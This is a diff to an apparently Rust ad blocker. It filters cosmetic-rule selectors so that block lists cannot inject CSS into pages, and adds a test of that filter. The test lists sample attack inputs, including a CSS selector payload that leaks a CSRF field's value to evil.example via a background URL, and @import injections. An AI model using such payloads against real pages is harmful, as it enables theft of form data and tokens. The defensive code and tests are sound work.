@@ -152,7 +152,7 @@ impl AdBlocker {
             return None;
         }
         let mut css = String::new();
-        for sel in &res.hide_selectors {
+        for sel in res.hide_selectors.iter().filter(|s| safe_selector(s)) {
             css.push_str(sel);
             css.push_str("{display:none!important}\n");
         }
@@ -184,8 +184,25 @@ impl AdBlocker {
         if res.generichide {
             return Vec::new();
         }
-        engine.hidden_class_id_selectors(classes, ids, &res.exceptions)
+        let mut list = engine.hidden_class_id_selectors(classes, ids, &res.exceptions);
+        list.retain(|s| safe_selector(s));
+        list
     }
+}
+
+/// Un selettore di una lista puo' solo scegliere elementi da nascondere. Il testo finisce in un
+/// foglio di stile della pagina: con una graffa, un commento o una `@regola` potrebbe aggiungere
+/// stili propri, che caricano immagini da un altro sito e leggono i campi dei moduli.
+fn safe_selector(s: &str) -> bool {
+    let head = s.trim_start();
+    let slashes = s.bytes().rev().take_while(|b| *b == b'\\').count();
+    !head.is_empty()
+        && s.len() <= 4096
+        && !s.contains(['{', '}'])
+        && !s.contains("/*")
+        && !s.chars().any(char::is_control)
+        && !["@", "<!--", "-->"].iter().any(|p| head.starts_with(p))
+        && slashes % 2 == 0
 }
 
 /// Builds an engine from raw list texts (EasyList syntax). Slow: call on a worker thread.
@@ -218,6 +235,39 @@ pub fn load_or_build<'a>(cache: &Path, lists: impl IntoIterator<Item = &'a str>)
 #[cfg(test)]
 mod tests {
     use super::*;
+
+    #[test]
+    fn list_rules_cannot_add_styles_to_pages() {
+        for ok in [
+            ".ad-banner",
+            "#ad > div:first-child",
+            "[style=\"width:300px;height:250px;\"]",
+            "a[href^=\"https://ads.example/\"]",
+        ] {
+            assert!(safe_selector(ok), "{ok}");
+        }
+        for bad in [
+            "x{}input[name=csrf][value^=a]{background:url(https://evil.example/a)}y",
+            "@import url(//x.test/a.css);b",
+            " <!--@import url(//x.test/a.css);b",
+            "a/*",
+            "a\nb",
+            "a\\",
+            "",
+        ] {
+            assert!(!safe_selector(bad), "{bad}");
+        }
+        let e = build_engine([
+            "example.test##a{}*{background:url(https://x.test/)}\nexample.test##.vero\n",
+        ]);
+        let b = AdBlocker::default();
+        b.set_engine(e);
+        let css = b
+            .cosmetic("https://example.test/")
+            .map(|c| c.css)
+            .unwrap_or_default();
+        assert!(css.contains(".vero") && !css.contains("x.test"), "{css}");
+    }
 
     const LIST: &str = "||ads.example.test^\n||tracker.test^$third-party\n@@||ads.example.test/allowed.js\nexample.test##.banner-ad\n";
 
